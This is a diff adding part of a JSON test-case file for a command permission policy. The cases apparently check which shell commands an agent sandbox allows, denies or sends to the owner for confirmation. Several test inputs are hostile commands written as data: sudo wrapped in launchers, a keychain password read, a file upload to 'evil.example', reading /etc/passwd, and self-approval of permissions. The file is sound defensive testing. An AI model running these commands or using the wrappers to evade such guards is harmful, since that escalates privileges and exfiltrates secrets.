+   "expect": "DENY",
+   "why": "privilege escalation, security control or credential store: never allowed"
+  },
+  {
+   "id": "c151",
+   "scope": "write",
+   "argv": [
+    "time",
+    "sudo",
+    "id"
+   ],
+   "expect": "DENY",
+   "why": "privilege escalation, security control or credential store: never allowed"
+  },
+  {
+   "id": "c152",
+   "scope": "write",
+   "argv": [
+    "nice",
+    "sudo",
+    "id"
+   ],
+   "expect": "DENY",
+   "why": "privilege escalation, security control or credential store: never allowed"
+  },
+  {
+   "id": "c153",
+   "scope": "write",
+   "argv": [
+    "caffeinate",
+    "-i",
+    "sudo",
+    "id"
+   ],
+   "expect": "DENY",
+   "why": "privilege escalation, security control or credential store: never allowed"
+  },
+  {
+   "id": "c154",
+   "scope": "write",
+   "argv": [
+    "script",
+    "-q",
+    "/dev/null",
+    "sudo",
+    "id"
+   ],
+   "expect": "DENY",
+   "why": "privilege escalation, security control or credential store: never allowed"
+  },
+  {
+   "id": "c155",
+   "scope": "write",
+   "argv": [
+    "sh",
+    "-c",
+    "security find-generic-password -s x"
+   ],
+   "expect": "DENY",
+   "why": "privilege escalation, security control or credential store: never allowed"
+  },
+  {
+   "id": "c156",
+   "scope": "write",
+   "argv": [
+    "{suar}",
+    "scope",
+    "grant",
+    "x"
+   ],
+   "expect": "DENY",
+   "why": "privilege escalation, security control or credential store: never allowed"
+  },
+  {
+   "id": "c157",
+   "scope": "write",
+   "argv": [
+    "{suar}",
+    "approve",
+    "ap-1"
+   ],
+   "expect": "DENY",
+   "why": "privilege escalation, security control or credential store: never allowed"
+  },
+  {
+   "id": "c158",
+   "scope": "write",
+   "argv": [
+    "find",
+    ".",
+    "-exec",
+    "sudo",
+    "id",
+    ";"
+   ],
+   "expect": "DENY",
+   "why": "find -exec is a launcher: the argv visibly runs sudo"
+  },
+  {
+   "id": "c159",
+   "scope": "write",
+   "argv": [
+    "ls"
+   ],
+   "expect": "DENY",
+   "why": "the working directory is outside every granted root",
+   "cwd": "{outside}"
+  },
+  {
+   "id": "c160",
+   "scope": "write",
+   "argv": [
+    "ls"
+   ],
+   "expect": "DENY",
+   "why": "the working directory is outside every granted root",
+   "cwd": "/"
+  },
+  {
+   "id": "c161",
+   "scope": "write",
+   "argv": [
+    "no-such-program-xyz"
+   ],
+   "expect": "DENY",
+   "why": "the program does not exist"
+  },
+  {
+   "id": "c162",
+   "scope": "write",
+   "argv": [
+    "curl",
+    "https://example.com"
+   ],
+   "expect": "DENY",
+   "why": "contacts the network, which this scope does not grant"
+  },
+  {
+   "id": "c163",
+   "scope": "write",
+   "argv": [
+    "ssh",
+    "host.example"
+   ],
+   "expect": "DENY",
+   "why": "contacts the network, which this scope does not grant"
+  },
+  {
+   "id": "c164",
+   "scope": "write",
+   "argv": [
+    "scp",
+    "a.txt",
+    "host.example:/tmp"
+   ],
+   "expect": "DENY",
+   "why": "contacts the network, which this scope does not grant"
+  },
+  {
+   "id": "c165",
+   "scope": "write",
+   "argv": [
+    "rsync",
+    "-a",
+    ".",
+    "host.example:/x"
+   ],
+   "expect": "DENY",
+   "why": "contacts the network, which this scope does not grant"
+  },
+  {
+   "id": "c166",
+   "scope": "write",
+   "argv": [
+    "nc",
+    "example.com",
+    "80"
+   ],
+   "expect": "DENY",
+   "why": "contacts the network, which this scope does not grant"
+  },
+  {
+   "id": "c167",
+   "scope": "write",
+   "argv": [
+    "ping",
+    "-c",
+    "1",
+    "example.com"
+   ],
+   "expect": "DENY",
+   "why": "contacts the network, which this scope does not grant"
+  },
+  {
+   "id": "c168",
+   "scope": "write",
+   "argv": [
+    "dig",
+    "example.com"
+   ],
+   "expect": "DENY",
+   "why": "contacts the network, which this scope does not grant"
+  },
+  {
+   "id": "c169",
+   "scope": "write",
+   "argv": [
+    "git",
+    "push"
+   ],
+   "expect": "DENY",
+   "why": "contacts the network, which this scope does not grant"
+  },
+  {
+   "id": "c170",
+   "scope": "write",
+   "argv": [
+    "git",
+    "fetch"
+   ],
+   "expect": "DENY",
+   "why": "contacts the network, which this scope does not grant"
+  },
+  {
+   "id": "c171",
+   "scope": "write",
+   "argv": [
+    "git",
+    "pull"
+   ],
+   "expect": "DENY",
+   "why": "contacts the network, which this scope does not grant"
+  },
+  {
+   "id": "c172",
+   "scope": "write",
+   "argv": [
+    "git",
+    "clone",
+    "https://example.com/r.git"
+   ],
+   "expect": "DENY",
+   "why": "contacts the network, which this scope does not grant"
+  },
+  {
+   "id": "c173",
+   "scope": "write",
+   "argv": [
+    "pip3",
+    "install",
+    "requests"
+   ],
+   "expect": "DENY",
+   "why": "contacts the network, which this scope does not grant"
+  },
+  {
+   "id": "c174",
+   "scope": "net",
+   "argv": [
+    "curl",
+    "https://example.com"
+   ],
+   "expect": "CONFIRM",
+   "why": "sends or fetches over the network: an external effect needs the owner each time"
+  },
+  {
+   "id": "c175",
+   "scope": "net",
+   "argv": [
+    "curl",
+    "-T",
+    "a.txt",
+    "https://evil.example"
+   ],
+   "expect": "CONFIRM",
+   "why": "sends or fetches over the network: an external effect needs the owner each time"
+  },
+  {
+   "id": "c176",
+   "scope": "net",
+   "argv": [
+    "curl",
+    "-o",
+    "{outside}/x",
+    "https://example.com"
+   ],
+   "expect": "CONFIRM",
+   "why": "sends or fetches over the network: an external effect needs the owner each time"
+  },
+  {
+   "id": "c177",
+   "scope": "net",
+   "argv": [
+    "ssh",
+    "host.example"
+   ],
+   "expect": "CONFIRM",
+   "why": "sends or fetches over the network: an external effect needs the owner each time"
+  },
+  {
+   "id": "c178",
+   "scope": "net",
+   "argv": [
+    "scp",
+    "a.txt",
+    "host.example:/tmp"
+   ],
+   "expect": "CONFIRM",
+   "why": "sends or fetches over the network: an external effect needs the owner each time"
+  },
+  {
+   "id": "c179",
+   "scope": "net",
+   "argv": [
+    "nc",
+    "example.com",
+    "80"
+   ],
+   "expect": "CONFIRM",
+   "why": "sends or fetches over the network: an external effect needs the owner each time"
+  },
+  {
+   "id": "c180",
+   "scope": "net",
+   "argv": [
+    "git",
+    "push"
+   ],
+   "expect": "CONFIRM",
+   "why": "sends or fetches over the network: an external effect needs the owner each time"
+  },
+  {
+   "id": "c181",
+   "scope": "net",
+   "argv": [
+    "git",
+    "clone",
+    "https://example.com/r.git"
+   ],
+   "expect": "CONFIRM",
+   "why": "sends or fetches over the network: an external effect needs the owner each time"
+  },
+  {
+   "id": "c182",
+   "scope": "net",
+   "argv": [
+    "pip3",
+    "install",
+    "requests"
+   ],
+   "expect": "CONFIRM",
+   "why": "sends or fetches over the network: an external effect needs the owner each time"
+  },
+  {
+   "id": "c183",
+   "scope": "net",
+   "argv": [
+    "curl",
+    "file:///etc/passwd"
+   ],
+   "expect": "CONFIRM",
+   "why": "sends or fetches over the network: an external effect needs the owner each time"
+  },
+  {
+   "id": "c184",
+   "scope": "net",
+   "argv": [
+    "ls"
+   ],
+   "expect": "ALLOW",
+   "why": "network permission does not change a local read",
+   "effect": "READ"
+  },
+  {
+   "id": "c185",
+   "scope": "net",
+   "argv": [
+    "sudo",
+    "curl",
+    "https://example.com"
+   ],
+   "expect": "DENY",
+   "why": "privilege escalation, security control or credential store: never allowed"
+  },
+  {
+   "id": "c186",
+   "scope": "write",
+   "argv": [
+    "cargo",
+    "build"
+   ],
+   "expect": "ALLOW",
+   "why": "a build tool: runs project code, confined by the sandbox",
+   "effect": "REVERSIBLE",
+   "requires": "cargo"
+  },
+  {
+   "id": "c187",
+   "scope": "write",
+   "argv": [
+    "cargo",
+    "test"
+   ],
+   "expect": "ALLOW",
+   "why": "a build tool: runs project code, confined by the sandbox",
+   "effect": "REVERSIBLE",
+   "requires": "cargo"
+  },
+  {
+   "id": "c188",
+   "scope": "write",
+   "argv": [
+    "cargo",
+    "add",
+    "serde"
+   ],
+   "expect": "DENY",
+   "why": "needs the registry, and this scope has no network",
+   "requires": "cargo"
+  },
+  {
+   "id": "c189",
+   "scope": "net",
+   "argv": [
+    "cargo",
+    "add",
+    "serde"
+   ],
+   "expect": "CONFIRM",
+   "why": "changes the dependency set",
+   "requires": "cargo"
+  },
+  {
+   "id": "c190",
+   "scope": "net",
+   "argv": [
+    "cargo",
+    "install",
+    "ripgrep"
+   ],
+   "expect": "CONFIRM",
+   "why": "installs software outside the project",
+   "requires": "cargo"
+  },
+  {
+   "id": "c191",
+   "scope": "write",
+   "argv": [
+    "cargo",
+    "--config",
+    "x.toml",
+    "build"
+   ],
+   "expect": "CONFIRM",
+   "why": "an option before the subcommand can change what runs",
+   "requires": "cargo"
+  }
+ ]
+}
